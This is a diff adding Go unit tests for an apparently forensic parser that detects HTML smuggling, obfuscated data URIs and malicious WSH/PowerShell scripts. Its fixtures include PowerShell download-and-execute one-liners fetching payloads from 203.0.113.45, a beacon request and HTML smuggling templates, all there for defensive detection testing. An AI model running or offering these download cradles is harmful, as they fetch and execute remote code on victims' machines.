@@ -4,10 +4,13 @@ import (
 	"bytes"
 	"compress/flate"
 	"compress/gzip"
+	"crypto/sha256"
 	"encoding/base64"
 	"encoding/binary"
+	"encoding/hex"
 	"os"
 	"path/filepath"
+	"strconv"
 	"strings"
 	"testing"
 	"unicode/utf16"
@@ -659,6 +662,293 @@ $run();
 		}
 		if !found {
 			t.Errorf("missing indicator %q in %v", want, res.Indicators)
+		}
+	}
+}
+
+func TestHTMLSmugglingEntityObfuscatedDataURI(t *testing.T) {
+	dir := t.TempDir()
+	p := New()
+
+	// Valid ZIP/OOXML local file header (PK\x03\x04)
+	zipPayload := append([]byte("PK\x03\x04\x14\x00\x00\x00\x08\x00"), []byte("xl/vbaProject.bin_synthetic_payload")...)
+	zipB64 := base64.StdEncoding.EncodeToString(zipPayload)
+	sum := sha256.Sum256(zipPayload)
+	wantSHA := hex.EncodeToString(sum[:])
+
+	// Entity-obfuscated MIME & scheme delimiters: numeric &#97;, hex &#x61;, named &sol; &colon;
+	htmlDoc := `<!DOCTYPE html><html><body>
+<a id="dl" download="report.xlsm" href="data&colon;&#97;pplic&#x61;tion&sol;vnd.ms-excel.sheet.macroEnabled.12;base64,` + zipB64 + `">Download Report</a>
+</body></html>`
+
+	rel := "Users/alice/Downloads/quarterly_statement.html"
+	if !p.Detect(rel) {
+		t.Fatalf("Detect(%q) = false, want true", rel)
+	}
+	full := writeTempScript(t, dir, rel, []byte(htmlDoc))
+
+	res, err := p.ParseWithContext(full, parsers.ParseContext{EvidencePath: rel})
+	if err != nil {
+		t.Fatalf("ParseWithContext: %v", err)
+	}
+	if len(res.Events) != 1 {
+		t.Fatalf("got %d events, want 1", len(res.Events))
+	}
+	ev := res.Events[0]
+	if ev.Extra["script_lang"] != "html" {
+		t.Errorf("script_lang = %q, want html", ev.Extra["script_lang"])
+	}
+	if ev.Extra["high_risk"] != "true" {
+		t.Errorf("high_risk = %q, want true", ev.Extra["high_risk"])
+	}
+	if !strings.Contains(ev.Extra["indicators"], "html_smuggling") {
+		t.Errorf("indicators = %q, missing html_smuggling", ev.Extra["indicators"])
+	}
+	if !strings.Contains(ev.Extra["indicators"], "html_entity_obfuscation") {
+		t.Errorf("indicators = %q, missing html_entity_obfuscation", ev.Extra["indicators"])
+	}
+	if ev.Extra["smuggled_filename"] != "report.xlsm" {
+		t.Errorf("smuggled_filename = %q, want report.xlsm", ev.Extra["smuggled_filename"])
+	}
+	if ev.Extra["smuggled_magic"] != "ooxml_or_zip" {
+		t.Errorf("smuggled_magic = %q, want ooxml_or_zip", ev.Extra["smuggled_magic"])
+	}
+	if ev.Extra["smuggled_mime"] != "application/vnd.ms-excel.sheet.macroenabled.12" {
+		t.Errorf("smuggled_mime = %q, want application/vnd.ms-excel.sheet.macroenabled.12", ev.Extra["smuggled_mime"])
+	}
+	if ev.Extra["smuggled_size"] != strconv.Itoa(len(zipPayload)) {
+		t.Errorf("smuggled_size = %q, want %d", ev.Extra["smuggled_size"], len(zipPayload))
+	}
+	if ev.Extra["smuggled_sha256"] != wantSHA {
+		t.Errorf("smuggled_sha256 = %q, want %q", ev.Extra["smuggled_sha256"], wantSHA)
+	}
+	if ev.Extra["deobfuscation_applied"] != "true" || !strings.Contains(ev.Extra["deobfuscation_stages"], "html_entity") {
+		t.Errorf("expected html_entity deobfuscation stage, got applied=%q stages=%q", ev.Extra["deobfuscation_applied"], ev.Extra["deobfuscation_stages"])
+	}
+
+	// Reversed attribute order, single quotes, nested double-encoded entities (&amp;#97;).
+	htmlNested := `<html><body><a href='&#100;&#97;&#116;&#97;&#58;&amp;#97;pplication&amp;sol;zip;base64,` + zipB64 + `' download='&#112;ayload.zip'>x</a></body></html>`
+	triage2 := AnalyzeContent("nested.htm", []byte(htmlNested))
+	if !triage2.Suspicious {
+		t.Fatal("expected nested entity-obfuscated data URI to be suspicious")
+	}
+	if triage2.SmuggledFilename != "payload.zip" || triage2.SmuggledMagic != "ooxml_or_zip" {
+		t.Errorf("nested triage mismatch: file=%q magic=%q", triage2.SmuggledFilename, triage2.SmuggledMagic)
+	}
+	if !strings.Contains(strings.Join(triage2.Indicators, ","), "html_entity_obfuscation") {
+		t.Errorf("missing html_entity_obfuscation: %v", triage2.Indicators)
+	}
+}
+
+func TestHTMLSmugglingPlainDataURIAndContainers(t *testing.T) {
+	// Synthetic ISO 9660 image with CD001 primary volume descriptor at offset 0x8001.
+	isoBuf := make([]byte, 0x8001+64)
+	copy(isoBuf[0x8001:], []byte("CD001"))
+	isoB64 := base64.StdEncoding.EncodeToString(isoBuf)
+	isoSum := sha256.Sum256(isoBuf)
+
+	htmlISO := `<!DOCTYPE html><html><body>
+<a download="payload.iso" href="data:application/octet-stream;base64,` + isoB64 + `">Open ISO</a>
+</body></html>`
+	res := AnalyzeContent("invoice.html", []byte(htmlISO))
+	if !res.Suspicious {
+		t.Fatal("expected plain ISO data URI smuggling to be suspicious")
+	}
+	if res.ScriptLang != "html" || !res.HighRisk {
+		t.Errorf("expected script_lang=html high_risk=true, got lang=%q high=%v", res.ScriptLang, res.HighRisk)
+	}
+	indStr := strings.Join(res.Indicators, ",")
+	if !strings.Contains(indStr, "html_smuggling") {
+		t.Errorf("indicators = %q, missing html_smuggling", indStr)
+	}
+	if strings.Contains(indStr, "html_entity_obfuscation") {
+		t.Errorf("unexpected html_entity_obfuscation on plain data URI: %q", indStr)
+	}
+	if res.SmuggledFilename != "payload.iso" || res.SmuggledMagic != "iso" || res.SmuggledSize != len(isoBuf) {
+		t.Errorf("unexpected ISO metadata: file=%q magic=%q size=%d", res.SmuggledFilename, res.SmuggledMagic, res.SmuggledSize)
+	}
+	if res.SmuggledSHA256 != hex.EncodeToString(isoSum[:]) {
+		t.Errorf("unexpected ISO sha256: %q", res.SmuggledSHA256)
+	}
+
+	// Test <iframe>, <embed>, <object> smuggling tags and magic classifiers.
+	peB64 := base64.StdEncoding.EncodeToString([]byte("MZ\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xff\xff\x00\x00"))
+	oleB64 := base64.StdEncoding.EncodeToString([]byte{0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1, 0x00, 0x00, 0x00, 0x00})
+	lnkB64 := base64.StdEncoding.EncodeToString([]byte{0x4c, 0x00, 0x00, 0x00, 0x01, 0x14, 0x02, 0x00, 0x00, 0x00, 0x00, 0x00})
+	elfB64 := base64.StdEncoding.EncodeToString([]byte("\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00"))
+
+	cases := []struct {
+		name      string
+		html      string
+		wantMagic string
+	}{
+		{"iframe_pe", `<iframe src="data:application/x-msdownload;base64,` + peB64 + `"></iframe>`, "pe_executable"},
+		{"embed_ole2", `<embed src="data:application/vnd.ms-excel;base64,` + oleB64 + `">`, "ole2"},
+		{"object_lnk", `<object data="data:application/octet-stream;base64,` + lnkB64 + `"></object>`, "lnk"},
+		{"a_elf", `<a href="data:application/octet-stream;base64,` + elfB64 + `" download="agent.elf">dl</a>`, "elf"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			r := AnalyzeContent("delivery.html", []byte(tc.html))
+			if !r.Suspicious || !r.HighRisk {
+				t.Fatalf("expected suspicious high-risk result, got %+v", r)
+			}
+			if r.SmuggledMagic != tc.wantMagic {
+				t.Errorf("SmuggledMagic = %q, want %q", r.SmuggledMagic, tc.wantMagic)
+			}
+			if !strings.Contains(strings.Join(r.Indicators, ","), "html_smuggling") {
+				t.Errorf("missing html_smuggling indicator: %v", r.Indicators)
+			}
+		})
+	}
+}
+
+func TestBenignHTMLDataURIsReturnZeroEvents(t *testing.T) {
+	dir := t.TempDir()
+	p := New()
+
+	pngBytes := append([]byte{0x89, 'P', 'N', 'G', '\r', '\n', 0x1a, '\n'}, bytes.Repeat([]byte{0x00}, 24)...)
+	pngB64 := base64.StdEncoding.EncodeToString(pngBytes)
+	woffBytes := append([]byte("wOF2"), bytes.Repeat([]byte{0x01}, 24)...)
+	woffB64 := base64.StdEncoding.EncodeToString(woffBytes)
+	cssB64 := base64.StdEncoding.EncodeToString([]byte("body { color: #333; font-family: sans-serif; }"))
+
+	benignHTML := `<!DOCTYPE html><html><head>
+<link rel="stylesheet" href="data:text/css;base64,` + cssB64 + `">
+<style>@font-face { font-family: 'Demo'; src: url(data:font/woff2;base64,` + woffB64 + `); }</style>
+</head><body>
+<img src="data:image/png;base64,` + pngB64 + `" alt="logo">
+<a href="https://portal.example.test/reports/q1.xlsm">View Report</a>
+<a download="chart.png" href="data:image/png;base64,` + pngB64 + `">Save Chart</a>
+<a download="export.csv" href="data:text/csv;base64,` + base64.StdEncoding.EncodeToString([]byte("id,name\n1,alice\n")) + `">Export CSV</a>
+</body></html>`
+
+	rel := "Users/alice/Documents/dashboard.html"
+	full := writeTempScript(t, dir, rel, []byte(benignHTML))
+	res, err := p.ParseWithContext(full, parsers.ParseContext{EvidencePath: rel})
+	if err != nil {
+		t.Fatalf("ParseWithContext: %v", err)
+	}
+	if len(res.Events) != 0 {
+		t.Fatalf("expected 0 events for benign HTML with image/font/CSS data URIs, got %d (%+v)", len(res.Events), res.Events)
+	}
+}
+
+func TestBrowserExtensionMinifiedJSSuppressedWhileStandaloneWSHDetected(t *testing.T) {
+	dir := t.TempDir()
+	p := New()
+
+	// Minified JS bundle containing strings that would trigger WSH jscript
+	// heuristics (powershell, cmd.exe /c, ActiveXObject, .Exec) if treated as WSH.
+	minifiedExtJS := `var _0x1=function(){var hint="powershell.exe -nop";var c="cmd.exe /c dir";var r=/foo/.exec(c);var x=new ActiveXObject("WScript.Shell");x.Run(hint);};`
+
+	extPaths := []string{
+		"Users/alice/AppData/Local/Google/Chrome/User Data/Default/Extensions/hdokiejnpimakedhajhdlcegeplioahd/4.152.3_0/background.js",
+		"Users/alice/AppData/Local/Google/Chrome/User Data/Profile 1/Extensions/hdokiejnpimakedhajhdlcegeplioahd/4.152.3_0/background-redux-new.js",
+		"Users/alice/AppData/Local/Microsoft/Edge/User Data/Default/Extensions/aabbccddeeffgghhiijjkkllmmnnoopp/1.2.3_0/bundle.js",
+		"Users/alice/AppData/Local/BraveSoftware/Brave-Browser/User Data/Default/Extensions/aabbccddeeffgghhiijjkkllmmnnoopp/2.0_0/bg.js",
+		"Users/alice/AppData/Roaming/Mozilla/Firefox/Profiles/abcd1234.default-release/extensions/addon@example.org/background.js",
+	}
+	for _, rel := range extPaths {
+		if p.Detect(rel) {
+			t.Errorf("Detect(%q) = true, want false (browser extension JS should be skipped)", rel)
+		}
+		full := writeTempScript(t, dir, rel, []byte(minifiedExtJS))
+		res, err := p.ParseWithContext(full, parsers.ParseContext{EvidencePath: rel})
+		if err != nil {
+			t.Fatalf("ParseWithContext(%q): %v", rel, err)
+		}
+		if len(res.Events) != 0 {
+			t.Errorf("expected 0 events for browser extension JS %q, got %d (%+v)", rel, len(res.Events), res.Events)
+		}
+	}
+
+	// Standalone WSH JS in user directories MUST still be detected.
+	wshDropper := `var sh = new ActiveXObject("WScript.Shell"); sh.Run("powershell.exe -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/p.ps1')", 0, false);`
+	standalonePaths := []string{
+		"Users/alice/Downloads/dropper.js",
+		"Users/alice/Desktop/invoice.js",
+		"Users/alice/AppData/Local/Temp/stage.js",
+		"Users/alice/AppData/Roaming/updater.js",
+		"ProgramData/helper.js",
+	}
+	for _, rel := range standalonePaths {
+		if !p.Detect(rel) {
+			t.Errorf("Detect(%q) = false, want true", rel)
+		}
+		full := writeTempScript(t, dir, rel, []byte(wshDropper))
+		res, err := p.ParseWithContext(full, parsers.ParseContext{EvidencePath: rel})
+		if err != nil {
+			t.Fatalf("ParseWithContext(%q): %v", rel, err)
+		}
+		if len(res.Events) != 1 || res.Events[0].EventType != model.EventScriptTriage {
+			t.Errorf("expected 1 EventScriptTriage for standalone WSH %q, got %d (%+v)", rel, len(res.Events), res.Events)
+		}
+	}
+}
+
+func TestOIDStringsNotExtractedAsIPs(t *testing.T) {
+	// Malicious PowerShell script embedding X.509/ASN.1 OIDs, version tuples,
+	// leading-zero quads, AND real external + internal IPv4 IOCs.
+	ps := `
+# Certificate OIDs:
+$oids = @(
+    "2.5.29.19",
+    "2.5.29.14",
+    "2.5.4.3",
+    "1.2.840.113549.1.1.11",
+    "1.3.6.1.5.5.7",
+    "1.3.6.1.4.1",
+    "1.3.6.1",
+    "1.3.14.3",
+    "2.16.840.1",
+    "2.23.140.1",
+    "0.1.2.3",
+    "01.2.3.4",
+    "10.01.2.3",
+    "10.20.30.40.50"
+)
+IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/stage.ps1')
+Invoke-WebRequest http://10.10.10.5:8080/beacon
+`
+	res := AnalyzeContent("Users/alice/Downloads/cert_loader.ps1", []byte(ps))
+	if !res.Suspicious {
+		t.Fatal("expected suspicious PowerShell script")
+	}
+
+	gotSet := map[string]bool{}
+	for _, ip := range res.IPs {
+		gotSet[ip] = true
+	}
+
+	for _, want := range []string{"203.0.113.45", "10.10.10.5"} {
+		if !gotSet[want] {
+			t.Errorf("expected real IP %q in res.IPs, got %v", want, res.IPs)
+		}
+	}
+
+	forbidden := []string{
+		"2.5.29.19", "2.5.29.14", "2.5.4.3",
+		"1.2.840.113", "549.1.1.11",
+		"1.3.6.1", "3.6.1.5", "6.1.5.5", "1.5.5.7", "3.6.1.4", "6.1.4.1",
+		"1.3.14.3", "2.16.840.1", "2.23.140.1",
+		"0.1.2.3", "01.2.3.4", "10.01.2.3",
+		"10.20.30.40", "20.30.40.50",
+	}
+	for _, bad := range forbidden {
+		if gotSet[bad] {
+			t.Errorf("OID/invalid tuple %q falsely extracted as IP in %v", bad, res.IPs)
+		}
+	}
+
+	// Verify IsExternalIPv4 also rejects OIDs and leading zeros while preserving
+	// private IP exclusion for Received-header callers.
+	if !IsExternalIPv4("203.0.113.45") {
+		t.Error("IsExternalIPv4(203.0.113.45) = false, want true")
+	}
+	for _, bad := range []string{"2.5.29.19", "2.5.29.14", "2.5.4.3", "1.3.6.1", "1.3.14.3", "2.23.140.1", "0.1.2.3", "01.2.3.4", "10.10.10.5"} {
+		if IsExternalIPv4(bad) {
+			t.Errorf("IsExternalIPv4(%q) = true, want false", bad)
 		}
 	}
 }
